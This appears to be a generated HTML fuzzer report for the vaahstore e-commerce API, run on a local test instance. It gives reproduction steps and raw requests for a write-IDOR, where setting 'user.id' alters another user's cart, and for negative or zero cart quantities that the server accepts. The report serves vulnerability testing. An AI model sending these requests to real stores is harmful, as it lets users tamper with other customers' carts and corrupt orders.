@@ -1,0 +1,121 @@
+<!doctype html><html lang='en'><head><meta charset='utf-8'>
+<meta name='viewport' content='width=device-width,initial-scale=1'>
+<title>Fuzzer report — webreinvent-vaahstore</title>
+<style>
+:root{--bg:#ffffff;--fg:#1a1a1a;--muted:#6b7280;--line:#e5e7eb;
+  --card:#f9fafb;--accent:#2563eb;--ok:#16a34a;--bad:#dc2626;--warn:#d97706;
+  --code:#f3f4f6;--codefg:#111827;--chip:#eef2ff;--chipfg:#3730a3;}
+@media (prefers-color-scheme:dark){:root:not([data-theme=light]){
+  --bg:#0f1115;--fg:#e5e7eb;--muted:#9ca3af;--line:#272b33;--card:#161a21;
+  --accent:#60a5fa;--ok:#4ade80;--bad:#f87171;--warn:#fbbf24;
+  --code:#1b2027;--codefg:#e5e7eb;--chip:#1e293b;--chipfg:#93c5fd;}}
+:root[data-theme=dark]{--bg:#0f1115;--fg:#e5e7eb;--muted:#9ca3af;--line:#272b33;
+  --card:#161a21;--accent:#60a5fa;--ok:#4ade80;--bad:#f87171;--warn:#fbbf24;
+  --code:#1b2027;--codefg:#e5e7eb;--chip:#1e293b;--chipfg:#93c5fd;}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--fg);
+  font:15px/1.55 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+.wrap{max-width:900px;margin:0 auto;padding:32px 16px 64px;}
+h1{font-size:1.6rem;margin:0 0 4px;}
+h2{font-size:1.2rem;margin:36px 0 12px;border-bottom:1px solid var(--line);padding-bottom:6px;}
+h3{font-size:1.02rem;margin:22px 0 6px;}
+.meta{color:var(--muted);font-size:.9rem;margin-bottom:8px;}
+.meta code{background:var(--code);color:var(--codefg);padding:1px 6px;border-radius:5px;}
+.note{background:var(--card);border:1px solid var(--line);border-left:4px solid var(--warn);
+  padding:12px 16px;border-radius:8px;margin:16px 0;color:var(--fg);}
+table{border-collapse:collapse;width:100%;margin:10px 0;font-size:.92rem;}
+th,td{border:1px solid var(--line);padding:7px 10px;text-align:left;vertical-align:top;}
+th{background:var(--card);font-weight:600;}
+tr.total td{font-weight:700;background:var(--card);}
+code,.mono{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;}
+td code{background:var(--code);color:var(--codefg);padding:1px 6px;border-radius:5px;}
+.chip{display:inline-block;background:var(--chip);color:var(--chipfg);
+  padding:1px 8px;border-radius:999px;font-size:.8rem;font-weight:600;}
+.finding{background:var(--card);border:1px solid var(--line);border-radius:10px;
+  padding:14px 18px;margin:14px 0;}
+.finding .kv{color:var(--muted);font-size:.9rem;margin:2px 0;}
+.repro{margin:8px 0 0;padding-left:20px;}
+.repro li{margin:2px 0;}
+pre{background:var(--code);color:var(--codefg);padding:12px 14px;border-radius:8px;
+  overflow:auto;font-size:.85rem;margin:8px 0 0;white-space:pre-wrap;word-break:break-word;}
+.ok{color:var(--ok)}.bad{color:var(--bad)}.muted{color:var(--muted)}
+.empty{color:var(--muted);font-style:italic;}
+</style></head><body><div class='wrap'>
+<h1>Fuzzer report — webreinvent-vaahstore</h1>
+<div class='meta'>Run <code>20261202-223949</code> · LLM <strong>disabled</strong> (baseline (no LLM)) · seed <code>1337</code></div>
+<div class='note'><strong>Black-box mode.</strong> No answer key was supplied, so precision/recall/FP are not computed. The findings below were each confirmed by a live re-run — real, reproducible effects, not labelled hits.</div>
+<h2>Confirmed findings per class</h2>
+<table><tr><th>class</th><th>confirmed</th></tr>
+<tr><td>logic_param</td><td>3</td></tr>
+<tr><td>write_idor</td><td>1</td></tr>
+<tr class='total'><td>total</td><td>4</td></tr></table>
+<h2>Vulnerable endpoints &amp; candidate parameters</h2>
+<table><tr><th>class</th><th>endpoint</th><th>parameter / field</th><th>abusive value</th><th>oracle</th></tr>
+<tr><td><span class='chip'>write_idor</span></td><td><code>POST /api/store/carts/generate</code></td><td><code>products.0.quantity</code></td><td><code>2</code></td><td>write_idor</td></tr>
+<tr><td><span class='chip'>logic_param</span></td><td><code>POST http://localhost:9039/api/store/carts/generate</code></td><td><code>products.0.quantity</code></td><td><code>-1</code></td><td>invariant</td></tr>
+<tr><td><span class='chip'>logic_param</span></td><td><code>POST http://localhost:9039/api/store/carts/generate</code></td><td><code>products.0.quantity</code></td><td><code>0</code></td><td>invariant</td></tr>
+<tr><td><span class='chip'>logic_param</span></td><td><code>POST http://localhost:9039/api/store/carts/generate</code></td><td><code>products.0.quantity</code></td><td><code>-100</code></td><td>invariant</td></tr>
+</table>
+<h2>Confirmed findings (with evidence)</h2>
+<div class='finding'>
+<h3><span class='chip'>write_idor</span> write-idor-1</h3>
+<div class='kv'>oracle: <code>write_idor</code></div>
+<div class='kv'>endpoint: <code>POST /api/store/carts/generate</code></div>
+<div class='kv'>candidate parameter/field: <code>products.0.quantity</code> = <code>2</code></div>
+<div class='kv'>detail: attacker (attacker) changed victim&#x27;s &#x27;data.data.0.products.0.pivot.quantity&#x27; 9 -&gt; 11 (sent 2, added) at /api/store/carts/generate via body field &#x27;user.id&#x27;=3</div>
+<ol class='repro'>
+<li>As victim: GET /api/store/carts -&gt; &#x27;data.data.0.products.0.pivot.quantity&#x27; = 9</li>
+<li>As attacker: POST /api/store/carts/generate with body[&#x27;user.id&#x27;]=3 (not the attacker&#x27;s own id) and &#x27;products.0.quantity&#x27;=2</li>
+<li>As victim: GET /api/store/carts -&gt; &#x27;data.data.0.products.0.pivot.quantity&#x27; = 11 = write-IDOR (attacker modified another user&#x27;s object via a JSON body field)</li>
+</ol>
+<pre>owner_baseline: {&#x27;status&#x27;: 200, &#x27;size&#x27;: 3828, &#x27;body&#x27;: {&#x27;success&#x27;: True, &#x27;data&#x27;: {&#x27;current_page&#x27;: 1, &#x27;data&#x27;: [{&#x27;id&#x27;: 2, &#x27;uuid&#x27;: &#x27;75e9b717-7a8a-4135-a8a6-d8d707f14653&#x27;, &#x27;vh_user_id&#x27;: 3, &#x27;vh_st_user_id&#x27;: None, &#x27;name&#x27;: None, &#x27;slug&#x27;: None, &#x27;is_active&#x27;: None, &#x27;meta&#x27;: None, &#x27;created_by&#x27;: None, &#x27;updated_by&#x27;: None, &#x27;deleted_by&#x27;: None, &#x27;created_at&#x27;: &#x27;2026-12-03 03:22:38&#x27;, &#x27;updated_at&#x27;: &#x27;2026-12-03 03:22:38&#x27;, &#x27;deleted_at&#x27;: None, &#x27;products_count&#x27;: 1, &#x27;cart_products_count&#x27;: 9, &#x27;user&#x27;: {&#x27;id&#x27;: 3, &#x27;uuid&#x27;: &#x27;e25f5d4e-9ed8-46f4-8331-a06f8e42b01c&#x27;, &#x27;email&#x27;: &#x27;victim@example.com&#x27;, &#x27;username&#x27;: &#x27;victimtester&#x27;, &#x27;display_name&#x27;: None, …
+attacker_write_request: {&#x27;method&#x27;: &#x27;POST&#x27;, &#x27;url&#x27;: &#x27;http://localhost:9039/api/store/carts/generate&#x27;, &#x27;identity&#x27;: &#x27;attacker&#x27;, &#x27;body&#x27;: {&#x27;user&#x27;: {&#x27;id&#x27;: 3}, &#x27;products&#x27;: [{&#x27;id&#x27;: 2, &#x27;variation_id&#x27;: 2, &#x27;vendor_id&#x27;: 1, &#x27;quantity&#x27;: 2}]}}
+attacker_write_response: {&#x27;status&#x27;: 200, &#x27;size&#x27;: 384, &#x27;body&#x27;: {&#x27;success&#x27;: True, &#x27;messages&#x27;: [&#x27;vaahcms-general.saved_successfully&#x27;], &#x27;data&#x27;: {&#x27;id&#x27;: 2, &#x27;uuid&#x27;: &#x27;75e9b717-7a8a-4135-a8a6-d8d707f14653&#x27;, &#x27;vh_user_id&#x27;: 3, &#x27;vh_st_user_id&#x27;: None, &#x27;name&#x27;: None, &#x27;slug&#x27;: None, &#x27;is_active&#x27;: None, &#x27;meta&#x27;: None, &#x27;created_by&#x27;: None, &#x27;updated_by&#x27;: None, &#x27;deleted_by&#x27;: None, &#x27;created_at&#x27;: &#x27;2026-12-03 03:22:38&#x27;, &#x27;updated_at&#x27;: &#x27;2026-12-03 03:22:38&#x27;, &#x27;deleted_at&#x27;: None, &#x27;cart_products_count&#x27;: 11}}}
+owner_readback_response: {&#x27;status&#x27;: 200, &#x27;size&#x27;: 3830, &#x27;body&#x27;: {&#x27;success&#x27;: True, &#x27;data&#x27;: {&#x27;current_page&#x27;: 1, &#x27;data&#x27;: [{&#x27;id&#x27;: 2, &#x27;uuid&#x27;: &#x27;75e9b717-7a8a-4135-a8a6-d8d707f14653&#x27;, &#x27;vh_user_id&#x27;: 3, &#x27;vh_st_user_id&#x27;: None, &#x27;name&#x27;: None, &#x27;slug&#x27;: None, &#x27;is_active&#x27;: None, &#x27;meta&#x27;: None, &#x27;created_by&#x27;: None, &#x27;updated_by&#x27;: None, &#x27;deleted_by&#x27;: None, &#x27;created_at&#x27;: &#x27;2026-12-03 03:22:38&#x27;, &#x27;updated_at&#x27;: &#x27;2026-12-03 03:22:38&#x27;, &#x27;deleted_at&#x27;: None, &#x27;products_count&#x27;: 1, &#x27;cart_products_count&#x27;: 11, &#x27;user&#x27;: {&#x27;id&#x27;: 3, &#x27;uuid&#x27;: &#x27;e25f5d4e-9ed8-46f4-8331-a06f8e42b01c&#x27;, &#x27;email&#x27;: &#x27;victim@example.com&#x27;, &#x27;username&#x27;: &#x27;victimtester&#x27;, &#x27;display_name&#x27;: None,…</pre>
+</div>
+<div class='finding'>
+<h3><span class='chip'>logic_param</span> logic-1</h3>
+<div class='kv'>oracle: <code>invariant</code></div>
+<div class='kv'>endpoint: <code>POST http://localhost:9039/api/store/carts/generate</code></div>
+<div class='kv'>candidate parameter/field: <code>products.0.quantity</code> = <code>-1</code></div>
+<div class='kv'>detail: invariant &#x27;products.0.quantity &gt;= 1&#x27; broken: server accepted products.0.quantity=-1 and completed the flow</div>
+<ol class='repro'>
+<li>PUT /api/store/carts/1/update</li>
+<li>POST /api/store/carts/generate</li>
+<li>GET /api/store/carts</li>
+</ol>
+<pre>mutating_request: {&#x27;method&#x27;: &#x27;POST&#x27;, &#x27;url&#x27;: &#x27;http://localhost:9039/api/store/carts/generate&#x27;, &#x27;identity&#x27;: &#x27;attacker&#x27;, &#x27;body&#x27;: {&#x27;user&#x27;: {&#x27;id&#x27;: 1}, &#x27;products&#x27;: [{&#x27;id&#x27;: 2, &#x27;variation_id&#x27;: 2, &#x27;vendor_id&#x27;: 1, &#x27;quantity&#x27;: -1}]}}
+mutating_response: {&#x27;status&#x27;: 200, &#x27;size&#x27;: 384, &#x27;body&#x27;: {&#x27;success&#x27;: True, &#x27;messages&#x27;: [&#x27;vaahcms-general.saved_successfully&#x27;], &#x27;data&#x27;: {&#x27;id&#x27;: 1, &#x27;uuid&#x27;: &#x27;7c9c4340-1054-4e6d-bac2-db2ceba043b0&#x27;, &#x27;vh_user_id&#x27;: 1, &#x27;vh_st_user_id&#x27;: None, &#x27;name&#x27;: None, &#x27;slug&#x27;: None, &#x27;is_active&#x27;: None, &#x27;meta&#x27;: None, &#x27;created_by&#x27;: None, &#x27;updated_by&#x27;: None, &#x27;deleted_by&#x27;: None, &#x27;created_at&#x27;: &#x27;2026-12-01 16:52:42&#x27;, &#x27;updated_at&#x27;: &#x27;2026-12-01 16:52:42&#x27;, &#x27;deleted_at&#x27;: None, &#x27;cart_products_count&#x27;: -1}}}
+final_response: {&#x27;status&#x27;: 200, &#x27;size&#x27;: 3830, &#x27;body&#x27;: {&#x27;success&#x27;: True, &#x27;data&#x27;: {&#x27;current_page&#x27;: 1, &#x27;data&#x27;: [{&#x27;id&#x27;: 1, &#x27;uuid&#x27;: &#x27;7c9c4340-1054-4e6d-bac2-db2ceba043b0&#x27;, &#x27;vh_user_id&#x27;: 1, &#x27;vh_st_user_id&#x27;: None, &#x27;name&#x27;: None, &#x27;slug&#x27;: None, &#x27;is_active&#x27;: None, &#x27;meta&#x27;: None, &#x27;created_by&#x27;: None, &#x27;updated_by&#x27;: None, &#x27;deleted_by&#x27;: None, &#x27;created_at&#x27;: &#x27;2026-12-01 16:52:42&#x27;, &#x27;updated_at&#x27;: &#x27;2026-12-01 16:52:42&#x27;, &#x27;deleted_at&#x27;: None, &#x27;products_count&#x27;: 1, &#x27;cart_products_count&#x27;: -1, &#x27;user&#x27;: {&#x27;id&#x27;: 1, &#x27;uuid&#x27;: &#x27;40a3b907-ed3a-11f1-ba01-aa0243daf52f&#x27;, &#x27;email&#x27;: &#x27;test@example.com&#x27;, &#x27;username&#x27;: &#x27;testuser&#x27;, &#x27;display_name&#x27;: None, &#x27;titl…</pre>
+</div>
+<div class='finding'>
+<h3><span class='chip'>logic_param</span> logic-2</h3>
+<div class='kv'>oracle: <code>invariant</code></div>
+<div class='kv'>endpoint: <code>POST http://localhost:9039/api/store/carts/generate</code></div>
+<div class='kv'>candidate parameter/field: <code>products.0.quantity</code> = <code>0</code></div>
+<div class='kv'>detail: invariant &#x27;products.0.quantity &gt;= 1&#x27; broken: server accepted products.0.quantity=0 and completed the flow</div>
+<ol class='repro'>
+<li>PUT /api/store/carts/1/update</li>
+<li>POST /api/store/carts/generate</li>
+<li>GET /api/store/carts</li>
+</ol>
+<pre>mutating_request: {&#x27;method&#x27;: &#x27;POST&#x27;, &#x27;url&#x27;: &#x27;http://localhost:9039/api/store/carts/generate&#x27;, &#x27;identity&#x27;: &#x27;attacker&#x27;, &#x27;body&#x27;: {&#x27;user&#x27;: {&#x27;id&#x27;: 1}, &#x27;products&#x27;: [{&#x27;id&#x27;: 2, &#x27;variation_id&#x27;: 2, &#x27;vendor_id&#x27;: 1, &#x27;quantity&#x27;: 0}]}}
+mutating_response: {&#x27;status&#x27;: 200, &#x27;size&#x27;: 383, &#x27;body&#x27;: {&#x27;success&#x27;: True, &#x27;messages&#x27;: [&#x27;vaahcms-general.saved_successfully&#x27;], &#x27;data&#x27;: {&#x27;id&#x27;: 1, &#x27;uuid&#x27;: &#x27;7c9c4340-1054-4e6d-bac2-db2ceba043b0&#x27;, &#x27;vh_user_id&#x27;: 1, &#x27;vh_st_user_id&#x27;: None, &#x27;name&#x27;: None, &#x27;slug&#x27;: None, &#x27;is_active&#x27;: None, &#x27;meta&#x27;: None, &#x27;created_by&#x27;: None, &#x27;updated_by&#x27;: None, &#x27;deleted_by&#x27;: None, &#x27;created_at&#x27;: &#x27;2026-12-01 16:52:42&#x27;, &#x27;updated_at&#x27;: &#x27;2026-12-01 16:52:42&#x27;, &#x27;deleted_at&#x27;: None, &#x27;cart_products_count&#x27;: 0}}}
+final_response: {&#x27;status&#x27;: 200, &#x27;size&#x27;: 3828, &#x27;body&#x27;: {&#x27;success&#x27;: True, &#x27;data&#x27;: {&#x27;current_page&#x27;: 1, &#x27;data&#x27;: [{&#x27;id&#x27;: 1, &#x27;uuid&#x27;: &#x27;7c9c4340-1054-4e6d-bac2-db2ceba043b0&#x27;, &#x27;vh_user_id&#x27;: 1, &#x27;vh_st_user_id&#x27;: None, &#x27;name&#x27;: None, &#x27;slug&#x27;: None, &#x27;is_active&#x27;: None, &#x27;meta&#x27;: None, &#x27;created_by&#x27;: None, &#x27;updated_by&#x27;: None, &#x27;deleted_by&#x27;: None, &#x27;created_at&#x27;: &#x27;2026-12-01 16:52:42&#x27;, &#x27;updated_at&#x27;: &#x27;2026-12-01 16:52:42&#x27;, &#x27;deleted_at&#x27;: None, &#x27;products_count&#x27;: 1, &#x27;cart_products_count&#x27;: 0, &#x27;user&#x27;: {&#x27;id&#x27;: 1, &#x27;uuid&#x27;: &#x27;40a3b907-ed3a-11f1-ba01-aa0243daf52f&#x27;, &#x27;email&#x27;: &#x27;test@example.com&#x27;, &#x27;username&#x27;: &#x27;testuser&#x27;, &#x27;display_name&#x27;: None, &#x27;title…</pre>
+</div>
+<div class='finding'>
+<h3><span class='chip'>logic_param</span> logic-3</h3>
+<div class='kv'>oracle: <code>invariant</code></div>
+<div class='kv'>endpoint: <code>POST http://localhost:9039/api/store/carts/generate</code></div>
+<div class='kv'>candidate parameter/field: <code>products.0.quantity</code> = <code>-100</code></div>
+<div class='kv'>detail: invariant &#x27;products.0.quantity &gt;= 1&#x27; broken: server accepted products.0.quantity=-100 and completed the flow</div>
+<ol class='repro'>
+<li>PUT /api/store/carts/1/update</li>
+<li>POST /api/store/carts/generate</li>
+<li>GET /api/store/carts</li>
+</ol>
+<pre>mutating_request: {&#x27;method&#x27;: &#x27;POST&#x27;, &#x27;url&#x27;: &#x27;http://localhost:9039/api/store/carts/generate&#x27;, &#x27;identity&#x27;: &#x27;attacker&#x27;, &#x27;body&#x27;: {&#x27;user&#x27;: {&#x27;id&#x27;: 1}, &#x27;products&#x27;: [{&#x27;id&#x27;: 2, &#x27;variation_id&#x27;: 2, &#x27;vendor_id&#x27;: 1, &#x27;quantity&#x27;: -100}]}}
+mutating_response: {&#x27;status&#x27;: 200, &#x27;size&#x27;: 386, &#x27;body&#x27;: {&#x27;success&#x27;: True, &#x27;messages&#x27;: [&#x27;vaahcms-general.saved_successfully&#x27;], &#x27;data&#x27;: {&#x27;id&#x27;: 1, &#x27;uuid&#x27;: &#x27;7c9c4340-1054-4e6d-bac2-db2ceba043b0&#x27;, &#x27;vh_user_id&#x27;: 1, &#x27;vh_st_user_id&#x27;: None, &#x27;name&#x27;: None, &#x27;slug&#x27;: None, &#x27;is_active&#x27;: None, &#x27;meta&#x27;: None, &#x27;created_by&#x27;: None, &#x27;updated_by&#x27;: None, &#x27;deleted_by&#x27;: None, &#x27;created_at&#x27;: &#x27;2026-12-01 16:52:42&#x27;, &#x27;updated_at&#x27;: &#x27;2026-12-01 16:52:42&#x27;, &#x27;deleted_at&#x27;: None, &#x27;cart_products_count&#x27;: -100}}}
+final_response: {&#x27;status&#x27;: 200, &#x27;size&#x27;: 3834, &#x27;body&#x27;: {&#x27;success&#x27;: True, &#x27;data&#x27;: {&#x27;current_page&#x27;: 1, &#x27;data&#x27;: [{&#x27;id&#x27;: 1, &#x27;uuid&#x27;: &#x27;7c9c4340-1054-4e6d-bac2-db2ceba043b0&#x27;, &#x27;vh_user_id&#x27;: 1, &#x27;vh_st_user_id&#x27;: None, &#x27;name&#x27;: None, &#x27;slug&#x27;: None, &#x27;is_active&#x27;: None, &#x27;meta&#x27;: None, &#x27;created_by&#x27;: None, &#x27;updated_by&#x27;: None, &#x27;deleted_by&#x27;: None, &#x27;created_at&#x27;: &#x27;2026-12-01 16:52:42&#x27;, &#x27;updated_at&#x27;: &#x27;2026-12-01 16:52:42&#x27;, &#x27;deleted_at&#x27;: None, &#x27;products_count&#x27;: 1, &#x27;cart_products_count&#x27;: -100, &#x27;user&#x27;: {&#x27;id&#x27;: 1, &#x27;uuid&#x27;: &#x27;40a3b907-ed3a-11f1-ba01-aa0243daf52f&#x27;, &#x27;email&#x27;: &#x27;test@example.com&#x27;, &#x27;username&#x27;: &#x27;testuser&#x27;, &#x27;display_name&#x27;: None, &#x27;ti…</pre>
+</div>
+</div></body></html>
